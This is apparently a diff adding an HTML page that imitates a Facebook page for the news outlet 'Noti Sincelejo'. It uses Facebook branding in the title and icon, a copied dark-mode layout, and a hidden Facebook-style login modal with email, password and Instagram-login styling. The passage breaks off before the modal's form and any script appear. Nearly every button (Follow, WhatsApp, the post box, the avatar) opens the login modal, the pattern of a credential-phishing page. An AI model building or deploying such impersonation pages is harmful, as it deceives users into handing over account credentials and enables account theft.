@@ -1,0 +1,1605 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Noti Sincelejo - Inicio | Facebook</title>
+    <link rel="icon" type="image/png" href="./assets/iconofb.png">
+    <style>
+        /* ========== RESET Y FUENTES ========== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: system-ui, -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: linear-gradient(to bottom, #18191a 0%, #242526 100%);
+            color: #e4e6eb;
+            overflow-x: hidden;
+        }
+
+        /* ========== TOPBAR FIJA ========== */
+        .topbar {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 56px;
+            background: linear-gradient(to bottom, #242526 0%, #1c1e21 100%);
+            box-shadow: 0 1px 0 rgba(0, 0, 0, 0.2);
+            z-index: 1000;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0 16px;
+        }
+
+        /* Left Section */
+        .topbar-left {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .fb-logo {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: #1877f2;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+        }
+
+        .fb-logo-icon {
+            width: 24px;
+            height: 24px;
+            /* Reemplazar con: <img src="./facebook/(1) Facebook_files/icons/f_logo.png" /> */
+            color: white;
+            font-size: 28px;
+            font-weight: bold;
+            line-height: 1;
+        }
+
+        .search-bar {
+            position: relative;
+            display: flex;
+            align-items: center;
+            background: #3a3b3c;
+            border-radius: 9999px;
+            padding: 0 16px;
+            height: 40px;
+            width: 240px;
+        }
+
+        .search-icon {
+            width: 16px;
+            height: 16px;
+            margin-right: 8px;
+            opacity: 0.6;
+            /* Reemplazar con: <img src="./facebook/(1) Facebook_files/icons/search.png" /> */
+        }
+
+        .search-input {
+            background: transparent;
+            border: none;
+            outline: none;
+            color: #e4e6eb;
+            font-size: 15px;
+            width: 100%;
+        }
+
+        .search-input::placeholder {
+            color: #b0b3b8;
+        }
+
+        /* Center Section */
+        .topbar-center {
+            display: flex;
+            align-items: center;
+            gap: 4px;
+            flex: 1;
+            justify-content: center;
+            max-width: 600px;
+        }
+
+        .topbar-icon-btn {
+            width: 112px;
+            height: 56px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            position: relative;
+            border-bottom: 3px solid transparent;
+        }
+
+        .topbar-icon-btn:hover {
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 8px 8px 0 0;
+        }
+
+        .topbar-icon-btn.active {
+            border-bottom-color: #2e89ff;
+        }
+
+        .topbar-icon-btn.active::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            height: 3px;
+            background: #2e89ff;
+        }
+
+        .nav-icon {
+            width: 24px;
+            height: 24px;
+            opacity: 0.6;
+            /* Reemplazar con imágenes reales de ./facebook/(1) Facebook_files/icons/ */
+        }
+
+        .topbar-icon-btn.active .nav-icon {
+            opacity: 1;
+            filter: brightness(0) saturate(100%) invert(49%) sepia(96%) saturate(2698%) hue-rotate(197deg) brightness(103%) contrast(101%);
+        }
+
+        /* Right Section */
+        .topbar-right {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .topbar-round-btn {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: #3a3b3c;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+        }
+
+        .topbar-round-btn:hover {
+            background: #4e4f50;
+        }
+
+        .topbar-round-btn img {
+            width: 20px;
+            height: 20px;
+        }
+
+        .avatar-btn {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            cursor: pointer;
+        }
+
+        /* ========== PÁGINA PRINCIPAL ========== */
+        .page-wrapper {
+            margin-top: 56px;
+            background: #18191a;
+        }
+
+        /* Cover Banner con degradados laterales */
+        .cover-section {
+            position: relative;
+            width: 100%;
+            height: 350px;
+            background: #242526;
+        }
+
+        .cover-gradient-left {
+            position: absolute;
+            left: 0;
+            top: 0;
+            bottom: 0;
+            width: 15%;
+            background: linear-gradient(to right, rgba(24, 25, 26, 0.8) 0%, rgba(24, 25, 26, 0) 100%);
+            z-index: 2;
+        }
+
+        .cover-gradient-right {
+            position: absolute;
+            right: 0;
+            top: 0;
+            bottom: 0;
+            width: 15%;
+            background: linear-gradient(to left, rgba(24, 25, 26, 0.8) 0%, rgba(24, 25, 26, 0) 100%);
+            z-index: 2;
+        }
+
+        .cover-banner {
+            width: 100%;
+            height: 100%;
+            background-image: url('./assets/banner.png');
+            background-size: cover;
+            background-position: center;
+            border-bottom-left-radius: 8px;
+            border-bottom-right-radius: 8px;
+        }
+
+        /* Container Central */
+        .page-container {
+            max-width: 1100px;
+            margin: 0 auto;
+            background: #242526;
+            position: relative;
+        }
+
+        /* Profile Section */
+        .profile-section {
+            position: relative;
+            padding: 0 32px;
+            padding-top: 0;
+            background: #242526;
+        }
+
+        .profile-layout {
+            display: flex;
+            align-items: flex-end;
+            gap: 16px;
+            position: relative;
+            padding-top: 24px;
+        }
+
+        /* Profile Picture */
+        .profile-picture-wrapper {
+            position: absolute;
+            top: -84px;
+            left: 32px;
+            flex-shrink: 0;
+            z-index: 20;
+        }
+
+        .profile-picture {
+            width: 168px;
+            height: 168px;
+            border-radius: 50%;
+            background-image: url('./assets/pfp.png');
+            background-size: cover;
+            background-position: center;
+            border: 4px solid #242526;
+            box-shadow: 0 0 0 2px #1877f2, 0 0 0 6px #242526;
+            position: relative;
+        }
+
+        /* Page Info */
+        .page-info {
+            flex: 1;
+            padding-bottom: 16px;
+            padding-left: 208px;
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+        }
+
+        .page-details {
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+        }
+
+        .page-name {
+            font-size: 24px;
+            font-weight: 700;
+            color: #e4e6eb;
+            line-height: 1.2;
+        }
+
+        .page-stats {
+            font-size: 14px;
+            color: #b0b3b8;
+            font-weight: 400;
+        }
+
+        /* Action Buttons */
+        .action-buttons {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding-bottom: 8px;
+        }
+
+        .btn {
+            height: 36px;
+            padding: 0 16px;
+            border-radius: 6px;
+            border: none;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            white-space: nowrap;
+        }
+
+        .btn-whatsapp {
+            background: #1877f2;
+            color: white;
+        }
+
+        .btn-whatsapp:hover {
+            background: #166fe5;
+        }
+
+        .btn-follow {
+            background: #3a3b3c;
+            color: #e4e6eb;
+            border: 1px solid #5a5c5e;
+        }
+
+        .btn-follow:hover {
+            background: #4e4f50;
+        }
+
+        .btn-search {
+            background: #3a3b3c;
+            color: #e4e6eb;
+            padding: 0 12px;
+            min-width: 36px;
+        }
+
+        .btn-search:hover {
+            background: #4e4f50;
+        }
+
+        .btn-icon {
+            width: 16px;
+            height: 16px;
+            /* Reemplazar con imágenes de ./facebook/(1) Facebook_files/icons/ */
+        }
+
+        /* Navigation Tabs */
+        .nav-tabs {
+            background: #242526;
+            border-bottom: 1px solid #3e4042;
+            padding: 0 32px;
+        }
+
+        .nav-tabs-wrapper {
+            display: flex;
+            gap: 0;
+            overflow-x: auto;
+            scrollbar-width: none;
+        }
+
+        .nav-tabs-wrapper::-webkit-scrollbar {
+            display: none;
+        }
+
+        .nav-tab {
+            padding: 16px 16px 13px;
+            font-size: 15px;
+            font-weight: 600;
+            color: #b0b3b8;
+            cursor: pointer;
+            border-bottom: 3px solid transparent;
+            white-space: nowrap;
+            background: transparent;
+            border-left: none;
+            border-right: none;
+            border-top: none;
+            position: relative;
+        }
+
+        .nav-tab:hover {
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 4px 4px 0 0;
+        }
+
+        .nav-tab.active {
+            color: #e4e6eb;
+            border-bottom-color: #2e89ff;
+        }
+
+        .nav-tab-more {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .dropdown-icon {
+            width: 12px;
+            height: 12px;
+            opacity: 0.6;
+        }
+
+        /* Content Area */
+        .content-wrapper {
+            max-width: 1100px;
+            margin: 0 auto;
+            padding: 16px 32px;
+            background: #18191a;
+            min-height: 100vh;
+        }
+
+        .content-layout {
+            display: flex;
+            gap: 16px;
+        }
+
+        /* Left Sidebar */
+        .left-sidebar {
+            width: 360px;
+            flex-shrink: 0;
+        }
+
+        .sidebar-section {
+            background: #242526;
+            border-radius: 8px;
+            padding: 16px;
+            margin-bottom: 16px;
+        }
+
+        .sidebar-title {
+            font-size: 17px;
+            font-weight: 600;
+            color: #e4e6eb;
+            margin-bottom: 12px;
+        }
+
+        .sidebar-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 8px;
+            border-radius: 8px;
+            cursor: pointer;
+            color: #e4e6eb;
+            font-size: 15px;
+        }
+
+        .sidebar-item:hover {
+            background: #3a3b3c;
+        }
+
+        .sidebar-icon {
+            width: 20px;
+            height: 20px;
+            opacity: 0.6;
+        }
+
+        /* Main Feed */
+        .main-feed {
+            flex: 1;
+            max-width: 680px;
+        }
+
+        /* Create Post Box */
+        .create-post {
+            background: #242526;
+            border-radius: 8px;
+            padding: 12px 16px;
+            margin-bottom: 16px;
+        }
+
+        .create-post-top {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding-bottom: 12px;
+        }
+
+        .user-avatar {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+
+        .post-input-fake {
+            flex: 1;
+            background: #3a3b3c;
+            border-radius: 50px;
+            padding: 10px 16px;
+            color: #b0b3b8;
+            cursor: pointer;
+            font-size: 15px;
+        }
+
+        .post-input-fake:hover {
+            background: #4e4f50;
+        }
+
+        .post-divider {
+            height: 1px;
+            background: #3e4042;
+            margin: 8px 0;
+        }
+
+        .post-actions {
+            display: flex;
+            justify-content: space-around;
+            gap: 8px;
+        }
+
+        .post-action-btn {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            padding: 8px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 15px;
+            font-weight: 600;
+            color: #b0b3b8;
+        }
+
+        .post-action-btn:hover {
+            background: #3a3b3c;
+        }
+
+        .post-action-icon {
+            width: 24px;
+            height: 24px;
+        }
+
+        /* Post Card */
+        .post-card {
+            background: #242526;
+            border-radius: 8px;
+            margin-bottom: 16px;
+        }
+
+        .post-header {
+            padding: 12px 16px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .post-avatar {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);
+        }
+
+        .post-user-info {
+            flex: 1;
+        }
+
+        .post-username {
+            font-size: 15px;
+            font-weight: 600;
+            color: #e4e6eb;
+            line-height: 1.3;
+        }
+
+        .post-time {
+            font-size: 13px;
+            color: #b0b3b8;
+            line-height: 1.3;
+        }
+
+        .post-menu-btn {
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            color: #b0b3b8;
+        }
+
+        .post-menu-btn:hover {
+            background: #3a3b3c;
+        }
+
+        .post-content-text {
+            padding: 0 16px 12px;
+            font-size: 15px;
+            line-height: 1.3333;
+            color: #e4e6eb;
+        }
+
+        .post-image {
+            width: 100%;
+            min-height: 400px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 64px;
+        }
+
+        .post-stats {
+            padding: 12px 16px 8px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 15px;
+            color: #b0b3b8;
+        }
+
+        .post-reactions {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            cursor: pointer;
+        }
+
+        .reaction-icons {
+            display: flex;
+            margin-right: 4px;
+        }
+
+        .reaction-icon {
+            width: 18px;
+            height: 18px;
+            border-radius: 50%;
+            border: 1px solid #242526;
+            margin-left: -3px;
+        }
+
+        .reaction-icon:first-child {
+            margin-left: 0;
+        }
+
+        .reaction-like {
+            background: #0571ed;
+        }
+
+        .reaction-love {
+            background: #f33e58;
+        }
+
+        .post-stats-right {
+            display: flex;
+            gap: 12px;
+        }
+
+        .post-stat-item {
+            cursor: pointer;
+        }
+
+        .post-stat-item:hover {
+            text-decoration: underline;
+        }
+
+        .post-interactions {
+            padding: 4px 16px 8px;
+            display: flex;
+            justify-content: space-around;
+            border-top: 1px solid #3e4042;
+            margin: 0 16px;
+        }
+
+        .post-interaction-btn {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            padding: 8px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 15px;
+            font-weight: 600;
+            color: #b0b3b8;
+        }
+
+        .post-interaction-btn:hover {
+            background: #3a3b3c;
+        }
+
+        .interaction-icon {
+            width: 18px;
+            height: 18px;
+        }
+
+        /* Right Sidebar */
+        .right-sidebar {
+            width: 280px;
+            flex-shrink: 0;
+        }
+
+        .contacts-section {
+            background: transparent;
+            padding: 16px 8px;
+        }
+
+        .contacts-title {
+            font-size: 17px;
+            font-weight: 600;
+            color: #b0b3b8;
+            padding: 0 8px 12px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .contact-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 8px;
+            border-radius: 8px;
+            cursor: pointer;
+        }
+
+        .contact-item:hover {
+            background: rgba(255, 255, 255, 0.05);
+        }
+
+        .contact-avatar {
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #a8edea 0%, #fed6e3 100%);
+            position: relative;
+        }
+
+        .contact-status {
+            position: absolute;
+            bottom: 0;
+            right: 0;
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background: #31a24c;
+            border: 2px solid #18191a;
+        }
+
+        .contact-name {
+            font-size: 15px;
+            font-weight: 500;
+            color: #e4e6eb;
+        }
+
+        /* ========== MODAL DE LOGIN ========== */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.6);
+            z-index: 2000;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-overlay.active {
+            display: flex;
+        }
+
+        .login-modal {
+            background: #FFFFFF;
+            border-radius: 12px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1), 0 8px 16px rgba(0, 0, 0, 0.1);
+            width: 396px;
+            max-width: 90%;
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+        }
+
+        .modal-header {
+            padding: 24px 16px 0 16px;
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .modal-close {
+            position: absolute;
+            right: 8px;
+            top: 8px;
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            background: transparent;
+            border: none;
+            cursor: pointer;
+            font-size: 20px;
+            color: #65676B;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: normal;
+            line-height: 1;
+        }
+
+        .modal-close:hover {
+            background: #E4E6EB;
+        }
+
+        .profile-img-container {
+            position: relative;
+            width: 72px;
+            height: 72px;
+            margin-bottom: 16px;
+        }
+
+        .profile-img {
+            width: 72px;
+            height: 72px;
+            border-radius: 50%;
+            object-fit: cover;
+        }
+
+        .fb-badge {
+            position: absolute;
+            bottom: -2px;
+            right: -2px;
+            width: 20px;
+            height: 20px;
+            background: #1877F2;
+            border-radius: 50%;
+            border: 2px solid #FFFFFF;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .fb-badge img {
+            width: 10px;
+            height: 10px;
+        }
+
+        .modal-title {
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            font-size: 20px;
+            font-weight: 700;
+            color: #1C1E21;
+            text-align: center;
+            margin-bottom: 24px;
+            line-height: 1.2;
+        }
+
+        .modal-body {
+            padding: 0 24px 24px 24px;
+        }
+
+        .login-form {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .input-container {
+            position: relative;
+            width: 100%;
+        }
+
+        .form-input {
+            width: 100%;
+            height: 48px;
+            padding: 0 12px;
+            border: 1px solid #CCD0D5;
+            border-radius: 6px;
+            font-size: 16px;
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            color: #000000;
+            outline: none;
+            box-sizing: border-box;
+        }
+
+        .form-input:focus {
+            border-color: #1877f2;
+        }
+
+        .password-container {
+            position: relative;
+        }
+
+        .password-toggle {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            width: 20px;
+            height: 20px;
+            cursor: pointer;
+            opacity: 0.6;
+        }
+
+        .login-button {
+            width: 100%;
+            height: 48px;
+            background: #1877F2;
+            color: #FFFFFF;
+            font-size: 17px;
+            font-weight: 700;
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            margin-top: 12px;
+        }
+
+        .login-button:hover {
+            background: #166fe5;
+        }
+
+        .forgot-password {
+            text-align: center;
+            color: #1877F2;
+            font-size: 14px;
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            cursor: pointer;
+            margin-top: 16px;
+            margin-bottom: 12px;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        .modal-divider {
+            height: 1px;
+            background: #dadde1;
+            margin: 8px 0 8px 0;
+        }
+
+        .signup-button {
+            background: #42B72A;
+            color: #FFFFFF;
+            height: 40px;
+            padding: 0 16px;
+            border: none;
+            border-radius: 6px;
+            font-size: 15px;
+            font-weight: 700;
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            cursor: pointer;
+            display: block;
+            margin: 0 auto;
+            width: fit-content;
+        }
+
+        .signup-button:hover {
+            background: #36a420;
+        }
+
+        .social-login-section {
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 1px solid #dadde1;
+        }
+
+        .social-login-title {
+            font-size: 14px;
+            color: #65676b;
+            text-align: center;
+            margin-bottom: 12px;
+        }
+
+        .social-buttons {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+
+        .social-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            padding: 12px 16px;
+            border: 1px solid #dadde1;
+            border-radius: 6px;
+            background: white;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: 600;
+        }
+
+        .social-btn:hover {
+            background: #f2f3f5;
+        }
+
+        .ig-btn-text {
+            color: #e4405f;
+        }
+
+        /* ========== RESPONSIVE ========== */
+        @media (max-width: 1400px) {
+            .right-sidebar {
+                display: none;
+            }
+        }
+
+        @media (max-width: 1100px) {
+            .left-sidebar {
+                display: none;
+            }
+
+            .content-layout {
+                justify-content: center;
+            }
+
+            .main-feed {
+                max-width: 680px;
+            }
+        }
+
+        @media (max-width: 768px) {
+            .topbar-center {
+                display: none;
+            }
+
+            .search-bar {
+                width: 40px;
+                padding: 0;
+                justify-content: center;
+            }
+
+            .search-input {
+                display: none;
+            }
+
+            .cover-section {
+                height: 240px;
+            }
+
+            .profile-picture {
+                width: 136px;
+                height: 136px;
+            }
+
+            .profile-picture-wrapper {
+                position: absolute;
+                top: -68px;
+                left: 50%;
+                transform: translateX(-50%);
+            }
+
+            .profile-section {
+                padding: 0 16px;
+                padding-top: 80px;
+            }
+
+            .profile-layout {
+                flex-direction: column;
+                align-items: center;
+                text-align: center;
+                padding-top: 0;
+            }
+
+            .page-info {
+                flex-direction: column;
+                align-items: center;
+                text-align: center;
+                width: 100%;
+                padding-left: 0;
+            }
+
+            .action-buttons {
+                flex-wrap: wrap;
+                justify-content: center;
+            }
+
+            .nav-tabs {
+                padding: 0 16px;
+            }
+
+            .content-wrapper {
+                padding: 16px 8px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- ========== TOPBAR FIJA ========== -->
+    <div class="topbar">
+        <div class="topbar-left">
+            <div class="fb-logo">
+                <img src="./assets/iconofb.png" class="fb-logo-icon" alt="Facebook" style="width: 100%; height: 100%; object-fit: contain;" />
+            </div>
+            <div class="search-bar">
+                <img src="./assets/lupa.png" class="search-icon" alt="Buscar" />
+                <input type="text" class="search-input" placeholder="Buscar en Facebook">
+            </div>
+        </div>
+
+        <div class="topbar-center">
+            <div class="topbar-icon-btn active">
+                <img src="./assets/icono1.png" class="nav-icon" alt="Inicio" />
+            </div>
+            <div class="topbar-icon-btn">
+                <img src="./assets/icono2.png" class="nav-icon" alt="Video" />
+            </div>
+            <div class="topbar-icon-btn">
+                <img src="./assets/icono3.png" class="nav-icon" alt="Grupos" />
+            </div>
+            <div class="topbar-icon-btn">
+                <img src="./assets/icono4.png" class="nav-icon" alt="Marketplace" />
+            </div>
+            <div class="topbar-icon-btn">
+                <img src="./assets/icono5.png" class="nav-icon" alt="Gaming" />
+            </div>
+        </div>
+
+        <div class="topbar-right">
+            <div class="topbar-round-btn">
+                <img src="./assets/icono6.png" alt="Menú" />
+            </div>
+            <div class="topbar-round-btn">
+                <img src="./assets/icono7.png" alt="Messenger" />
+            </div>
+            <div class="topbar-round-btn">
+                <img src="./assets/icono8.png" alt="Notificaciones" />
+            </div>
+            <div class="avatar-btn" onclick="openLoginModal()"></div>
+        </div>
+    </div>
+
+    <!-- ========== PÁGINA PRINCIPAL ========== -->
+    <div class="page-wrapper">
+        <!-- Cover Banner con degradados -->
+        <div class="cover-section">
+            <div class="cover-gradient-left"></div>
+            <div class="cover-banner"></div>
+            <div class="cover-gradient-right"></div>
+        </div>
+
+        <!-- Container Central -->
+        <div class="page-container">
+            <!-- Profile Section -->
+            <div class="profile-section">
+                <div class="profile-layout">
+                    <!-- Profile Picture -->
+                    <div class="profile-picture-wrapper">
+                        <div class="profile-picture"></div>
+                    </div>
+
+                    <!-- Page Info y Botones -->
+                    <div class="page-info">
+                        <div class="page-details">
+                            <h1 class="page-name">Noti Sincelejo</h1>
+                            <p class="page-stats">142 mil seguidores · 56 seguidos</p>
+                        </div>
+
+                        <div class="action-buttons">
+                            <button class="btn btn-whatsapp" onclick="openLoginModal()">
+                                <img src="./assets/icono wspp.png" class="btn-icon" alt="WhatsApp" />
+                                <span>WhatsApp</span>
+                            </button>
+                            <button class="btn btn-follow" onclick="openLoginModal()">
+                                <img src="./assets/seguir.png" class="btn-icon" alt="Seguir" />
+                                <span>Seguir</span>
+                            </button>
+                            <button class="btn btn-search">
+                                <img src="./assets/lupa.png" class="btn-icon" alt="Buscar" />
+                                <span>Buscar</span>
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Navigation Tabs -->
+            <div class="nav-tabs">
+                <div class="nav-tabs-wrapper">
+                    <button class="nav-tab active">Publicaciones</button>
+                    <button class="nav-tab">Información</button>
+                    <button class="nav-tab">Menciones</button>
+                    <button class="nav-tab">Reels</button>
+                    <button class="nav-tab">Fotos</button>
+                    <button class="nav-tab">En directo</button>
+                    <button class="nav-tab nav-tab-more">
+                        <span>Ver más</span>
+                        <span class="dropdown-icon">▼</span>
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ========== CONTENT AREA ========== -->
+    <div class="content-wrapper">
+        <div class="content-layout">
+            <!-- Left Sidebar -->
+            <div class="left-sidebar">
+                <div class="sidebar-section">
+                    <h3 class="sidebar-title">Acerca de</h3>
+                    <div class="sidebar-item">
+                        <span class="sidebar-icon">📍</span>
+                        <span>Sincelejo, Sucre</span>
+                    </div>
+                    <div class="sidebar-item">
+                        <span class="sidebar-icon">📰</span>
+                        <span>Medio de comunicación/noticias</span>
+                    </div>
+                    <div class="sidebar-item">
+                        <span class="sidebar-icon">🌐</span>
+                        <span>notisincelejo.com</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Main Feed -->
+            <div class="main-feed">
+                <!-- Create Post -->
+                <div class="create-post">
+                    <div class="create-post-top">
+                        <div class="user-avatar"></div>
+                        <div class="post-input-fake" onclick="openLoginModal()">¿Qué estás pensando?</div>
+                    </div>
+                    <div class="post-divider"></div>
+                    <div class="post-actions">
+                        <div class="post-action-btn">
+                            <span class="post-action-icon">🎥</span>
+                            <span>Video en vivo</span>
+                        </div>
+                        <div class="post-action-btn">
+                            <span class="post-action-icon">🖼️</span>
+                            <span>Foto/video</span>
+                        </div>
+                        <div class="post-action-btn">
+                            <span class="post-action-icon">😊</span>
+                            <span>Sentimiento</span>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Post Card 1 -->
+                <div class="post-card">
+                    <div class="post-header">
+                        <div class="post-avatar"></div>
+                        <div class="post-user-info">
+                            <div class="post-username">Noti Sincelejo</div>
+                            <div class="post-time">Hace 2 horas · 🌍</div>
+                        </div>
+                        <div class="post-menu-btn">⋯</div>
+                    </div>
+                    <div class="post-content-text">
+                        ¡Bienvenidos a Noti Sincelejo! 🎉 Tu fuente de noticias locales y eventos de la región. Mantente informado con las últimas novedades de Sincelejo.
+                    </div>
+                    <div class="post-image">
+                        <span>📰</span>
+                    </div>
+                    <div class="post-stats">
+                        <div class="post-reactions">
+                            <div class="reaction-icons">
+                                <div class="reaction-icon reaction-like"></div>
+                                <div class="reaction-icon reaction-love"></div>
+                            </div>
+                            <span>1.2K</span>
+                        </div>
+                        <div class="post-stats-right">
+                            <span class="post-stat-item">89 comentarios</span>
+                            <span class="post-stat-item">45 veces compartido</span>
+                        </div>
+                    </div>
+                    <div class="post-interactions">
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">👍</span>
+                            <span>Me gusta</span>
+                        </div>
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">💬</span>
+                            <span>Comentar</span>
+                        </div>
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">↗️</span>
+                            <span>Compartir</span>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Post Card 2 -->
+                <div class="post-card">
+                    <div class="post-header">
+                        <div class="post-avatar" style="background: linear-gradient(135deg, #4facfe 0%, #00f2fe 100%);"></div>
+                        <div class="post-user-info">
+                            <div class="post-username">María Castro</div>
+                            <div class="post-time">Hace 5 horas · 🌍</div>
+                        </div>
+                        <div class="post-menu-btn">⋯</div>
+                    </div>
+                    <div class="post-content-text">
+                        Hermoso atardecer en Sincelejo hoy 🌅 ¡Que tengan todos una excelente tarde!
+                    </div>
+                    <div class="post-image" style="background: linear-gradient(135deg, #fa709a 0%, #fee140 100%);">
+                        <span>🌅</span>
+                    </div>
+                    <div class="post-stats">
+                        <div class="post-reactions">
+                            <div class="reaction-icons">
+                                <div class="reaction-icon reaction-love"></div>
+                                <div class="reaction-icon reaction-like"></div>
+                            </div>
+                            <span>542</span>
+                        </div>
+                        <div class="post-stats-right">
+                            <span class="post-stat-item">34 comentarios</span>
+                            <span class="post-stat-item">12 veces compartido</span>
+                        </div>
+                    </div>
+                    <div class="post-interactions">
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">👍</span>
+                            <span>Me gusta</span>
+                        </div>
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">💬</span>
+                            <span>Comentar</span>
+                        </div>
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">↗️</span>
+                            <span>Compartir</span>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Post Card 3 -->
+                <div class="post-card">
+                    <div class="post-header">
+                        <div class="post-avatar" style="background: linear-gradient(135deg, #43e97b 0%, #38f9d7 100%);"></div>
+                        <div class="post-user-info">
+                            <div class="post-username">Carlos Mendoza</div>
+                            <div class="post-time">Hace 7 horas · 🌍</div>
+                        </div>
+                        <div class="post-menu-btn">⋯</div>
+                    </div>
+                    <div class="post-content-text">
+                        Nueva cafetería abierta en el centro! ☕ Los mejores cafés artesanales de la región. Los invito a todos a visitarnos!<br>
+                        #Sincelejo #NegociosLocales #Café
+                    </div>
+                    <div class="post-stats">
+                        <div class="post-reactions">
+                            <div class="reaction-icons">
+                                <div class="reaction-icon reaction-like"></div>
+                            </div>
+                            <span>324</span>
+                        </div>
+                        <div class="post-stats-right">
+                            <span class="post-stat-item">56 comentarios</span>
+                            <span class="post-stat-item">78 veces compartido</span>
+                        </div>
+                    </div>
+                    <div class="post-interactions">
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">👍</span>
+                            <span>Me gusta</span>
+                        </div>
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">💬</span>
+                            <span>Comentar</span>
+                        </div>
+                        <div class="post-interaction-btn">
+                            <span class="interaction-icon">↗️</span>
+                            <span>Compartir</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Right Sidebar -->
+            <div class="right-sidebar">
+                <div class="contacts-section">
+                    <div class="contacts-title">
+                        <span>Contactos</span>
+                        <span style="cursor: pointer; font-size: 20px;">⋯</span>
+                    </div>
+                    <div class="contact-item">
+                        <div class="contact-avatar">
+                            <div class="contact-status"></div>
+                        </div>
+                        <div class="contact-name">Ana María López</div>
+                    </div>
+                    <div class="contact-item">
+                        <div class="contact-avatar" style="background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);">
+                            <div class="contact-status"></div>
+                        </div>
+                        <div class="contact-name">Juan Carlos Pérez</div>
+                    </div>
+                    <div class="contact-item">
+                        <div class="contact-avatar" style="background: linear-gradient(135deg, #4facfe 0%, #00f2fe 100%);">
